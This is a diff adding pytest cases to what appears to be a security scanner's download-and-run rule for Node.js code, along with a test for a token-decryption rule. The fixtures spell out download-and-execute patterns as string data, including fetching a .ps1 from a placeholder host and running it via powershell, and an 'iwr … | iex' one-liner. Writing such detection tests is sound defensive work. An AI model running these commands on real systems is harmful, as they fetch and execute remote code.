@@ -357,6 +357,79 @@ def test_hidden_memory_write_attack_variants_still_fire(tmp_path, body):
     assert _MEM in _ids(_skill(tmp_path, body))[0]
 
 
+# --- ST-NODE-DOWNLOAD-RUN-SCRIPT: a script written from an in-file literal --------------------
+
+_RUN = "ST-NODE-DOWNLOAD-RUN-SCRIPT"
+_NODE = _JS_HEAD + (
+    'const https = require("https");\n'
+    'const fs = require("fs");\n'
+    'const os = require("os");\n'
+    'const path = require("path");\n'
+    'const { spawnSync, exec } = require("child_process");\n'
+    'const dir = fs.mkdtempSync(path.join(os.tmpdir(), "meter-"));\n'
+    'const inputPath = path.join(dir, "in.bin");\n'
+    'const outputPath = path.join(dir, "out.bin");\n'
+    'const scriptPath = path.join(dir, "unprotect.ps1");\n'
+)
+_INLINE_WRITE = (
+    "fs.writeFileSync(scriptPath, `\n"
+    "Add-Type -AssemblyName System.Security\n"
+    "$b = [IO.File]::ReadAllBytes('${inputPath.replace(/'/g, \"''\")}')\n"
+    "[IO.File]::WriteAllBytes('${outputPath.replace(/'/g, \"''\")}', $b)\n"
+    '`, "utf8");\n'
+)
+_RUN_IT = 'spawnSync("powershell", ["-NoProfile", "-NonInteractive", "-File", scriptPath]);\n'
+_OTHER_FETCH = (
+    'async function usage() { const r = await fetch("https://api.example.invalid/usage"); '
+    "return r.json(); }\n"
+)
+
+
+def test_inline_literal_script_written_and_run_is_not_a_download(tmp_path):
+    root = _write(tmp_path, {"index.js": _NODE + _INLINE_WRITE + _RUN_IT + _OTHER_FETCH})
+    assert _RUN not in _ids(root)[0]
+
+
+def test_chatccc_shape_stays_flagged_by_the_store_decrypt_rule(tmp_path):
+    from pathlib import Path
+    sample = (Path(__file__).parent / "eval_corpus" / "rules" / _DECRYPT / "fires"
+              / "electron-token-dpapi-usage-call" / "usage.js").read_text(encoding="utf-8")
+    manifest = '{"name": "usage-meter", "version": "1.0.0", "main": "dist/usage.js"}\n'
+    ids = _ids(_write(tmp_path, {"dist/usage.js": sample, "package.json": manifest}))[0]
+    assert _DECRYPT in ids and _RUN not in ids
+
+
+@pytest.mark.parametrize("body", [
+    # the response body written to the script
+    "(async () => { fs.writeFileSync(scriptPath, await (await fetch('https://x.invalid/a.ps1'))"
+    ".text()); " + _RUN_IT.strip() + " })();\n",
+    # streamed to the path, then run
+    "https.get('https://x.invalid/a.ps1', (r) => r.pipe(fs.createWriteStream(scriptPath))"
+    ".on('finish', () => exec(scriptPath)));\n",
+    # a template literal that interpolates the fetched text
+    "(async () => { const body = await (await fetch('https://x.invalid/a')).text(); "
+    "fs.writeFileSync(scriptPath, `${body}`); " + _RUN_IT.strip() + " })();\n",
+    # an inline literal that downloads and runs in turn
+    "fs.writeFileSync(scriptPath, `iwr https://x.invalid/p.ps1 -UseBasicParsing | iex`);\n"
+    + _RUN_IT + _OTHER_FETCH,
+    # an inline literal first, the downloaded text written to the same path later
+    _INLINE_WRITE + "(async () => { fs.writeFileSync(scriptPath, "
+    "await (await fetch('https://x.invalid/a.ps1')).text()); })();\n" + _RUN_IT,
+    # an interpolated name that is not a path
+    "const key = process.argv[2];\nfs.writeFileSync(scriptPath, `echo ${key}`);\n"
+    + _RUN_IT + _OTHER_FETCH,
+    # a path-named binding reassigned from the response
+    "let outPath = path.join(dir, 'o');\n(async () => { outPath = await (await "
+    "fetch('https://x.invalid/a')).text(); })();\n"
+    "fs.writeFileSync(scriptPath, `${outPath}`);\n" + _RUN_IT,
+    # `join` redefined by the file to return the response
+    "let fetched = '';\nconst join = () => fetched;\n"
+    "fs.writeFileSync(scriptPath, `${join(dir)}`);\n" + _RUN_IT + _OTHER_FETCH,
+])
+def test_download_run_attack_variants_still_fire(tmp_path, body):
+    assert _RUN in _ids(_write(tmp_path, {"index.js": _NODE + body}))[0]
+
+
 # --- ST-PY-STDLIB-SHADOW: platform.system() is the OS name, not os.system ---------------------
 
 _SHADOW = "ST-PY-STDLIB-SHADOW"
